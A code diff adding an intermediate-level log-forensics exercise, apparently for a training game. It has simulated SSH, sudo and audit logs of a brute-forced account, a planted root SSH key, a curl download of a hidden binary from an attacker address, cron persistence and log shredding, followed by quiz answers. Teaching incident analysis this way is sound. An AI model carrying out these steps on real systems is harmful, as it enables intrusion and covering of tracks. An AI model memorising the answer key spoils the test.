@@ -361,6 +361,37 @@ export const SCENARIOS = [
   ]
  },
  {
+  "id": "key",
+  "title": "The way back in",
+  "level": "Intermediate",
+  "blurb": "The stolen account was locked, but the attacker came back the next day. Find out how.",
+  "text": "2026-12-14T08:02:10+00:00 files-01 sshd[2107]: Accepted publickey for priya from 192.0.2.18 port 52107 ssh2\n2026-12-14T08:05:00+00:00 files-01 sudo:   priya : TTY=pts/0 ; PWD=/home/priya ; USER=root ; COMMAND=/usr/bin/systemctl status smbd\n2026-12-14T09:00:41+00:00 files-01 sshd[2114]: Accepted password for support from 192.0.2.40 port 52114 ssh2\n2026-12-14T09:20:00+00:00 files-01 sshd[2140]: Disconnected from user support 192.0.2.40 port 52119\n2026-12-14T14:30:00+00:00 files-01 sudo:   priya : TTY=pts/0 ; PWD=/home/priya ; USER=root ; COMMAND=/usr/bin/apt-get update\n2026-12-14T14:51:04+00:00 files-01 sshd[2121]: Failed password for support from 203.0.113.61 port 52121 ssh2\n2026-12-14T14:51:19+00:00 files-01 sshd[2128]: Failed password for support from 203.0.113.61 port 52128 ssh2\n2026-12-14T14:51:33+00:00 files-01 sshd[2135]: Failed password for support from 203.0.113.61 port 52135 ssh2\n2026-12-14T14:51:48+00:00 files-01 sshd[2142]: Failed password for support from 203.0.113.61 port 52142 ssh2\n2026-12-14T14:52:02+00:00 files-01 sshd[2149]: Failed password for support from 203.0.113.61 port 52149 ssh2\n2026-12-14T14:52:21+00:00 files-01 sshd[2156]: Failed password for support from 203.0.113.61 port 52156 ssh2\n2026-12-14T14:53:02+00:00 files-01 sshd[2163]: Accepted password for support from 203.0.113.61 port 52163 ssh2\n2026-12-14T14:54:20+00:00 files-01 sudo:   support : TTY=pts/0 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/ls -la /root/.ssh\n2026-12-14T14:55:06+00:00 files-01 sudo:   support : TTY=pts/0 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/tee -a /root/.ssh/authorized_keys\n2026-12-14T14:55:50+00:00 files-01 sshd[2190]: Disconnected from user support 203.0.113.61 port 52197\n2026-12-14T15:40:12+00:00 files-01 sshd[2170]: Accepted publickey for priya from 192.0.2.18 port 52170 ssh2\n2026-12-14T15:42:00+00:00 files-01 sudo:   priya : TTY=pts/0 ; PWD=/home/priya ; USER=root ; COMMAND=/usr/bin/grep support /var/log/auth.log\n2026-12-14T15:44:30+00:00 files-01 sudo:   priya : TTY=pts/0 ; PWD=/home/priya ; USER=root ; COMMAND=/usr/sbin/usermod --lock support\n2026-12-14T16:10:05+00:00 files-01 sshd[2177]: Failed password for support from 203.0.113.61 port 52177 ssh2\n2026-12-14T16:10:21+00:00 files-01 sshd[2184]: Failed password for support from 203.0.113.61 port 52184 ssh2\n2026-12-15T08:01:33+00:00 files-01 sshd[2191]: Accepted publickey for priya from 192.0.2.18 port 52191 ssh2\n2026-12-15T08:04:00+00:00 files-01 sudo:   priya : TTY=pts/0 ; PWD=/home/priya ; USER=root ; COMMAND=/usr/bin/systemctl status smbd\n2026-12-15T11:37:09+00:00 files-01 sshd[2198]: Accepted publickey for root from 198.51.100.140 port 52198 ssh2\nnode=files-01 type=SYSCALL msg=audit(1797334682.204:883): arch=c000003e syscall=59 success=yes exit=0 pid=2205 auid=0 uid=0 comm=\"curl\" exe=\"/usr/bin/curl\" AUID=\"root\" UID=\"root\"\nnode=files-01 type=EXECVE msg=audit(1797334682.204:883): argc=4 a0=\"/usr/bin/curl\" a1=\"-so\" a2=\"/usr/local/bin/.sync\" a3=\"http://198.51.100.140/sync\"\nnode=files-01 type=SYSCALL msg=audit(1797334755.204:886): arch=c000003e syscall=59 success=yes exit=0 pid=2212 auid=0 uid=0 comm=\"crontab\" exe=\"/usr/bin/crontab\" AUID=\"root\" UID=\"root\"\nnode=files-01 type=EXECVE msg=audit(1797334755.204:886): argc=2 a0=\"/usr/bin/crontab\" a1=\"/tmp/.c\"\nnode=files-01 type=SYSCALL msg=audit(1797335031.204:889): arch=c000003e syscall=59 success=yes exit=0 pid=2219 auid=0 uid=0 comm=\"shred\" exe=\"/usr/bin/shred\" AUID=\"root\" UID=\"root\"\nnode=files-01 type=EXECVE msg=audit(1797335031.204:889): argc=3 a0=\"/usr/bin/shred\" a1=\"-u\" a2=\"/var/log/auth.log.1\"\n2026-12-15T11:45:20+00:00 files-01 sshd[2301]: Disconnected from user root 198.51.100.140 port 52280\n2026-12-15T13:15:02+00:00 files-01 sshd[2226]: Accepted publickey for priya from 192.0.2.18 port 52226 ssh2",
+  "questions": [
+   {
+    "q": "Which account did they guess the password for?",
+    "a": "support"
+   },
+   {
+    "q": "Which account did they add their own SSH key to?",
+    "a": "root",
+    "why": "The key works like a spare door key. Locking \"support\" didn't change it."
+   },
+   {
+    "q": "Which address did they come back from?",
+    "a": "198.51.100.140"
+   },
+   {
+    "q": "Which program did they download?",
+    "a": "/usr/local/bin/.sync",
+    "also": [
+     ".sync",
+     "sync"
+    ],
+    "why": "Names that start with a dot are hidden in a normal file listing."
+   }
+  ]
+ },
+ {
   "id": "benign",
   "title": "Noisy but harmless",
   "level": "Beginner",
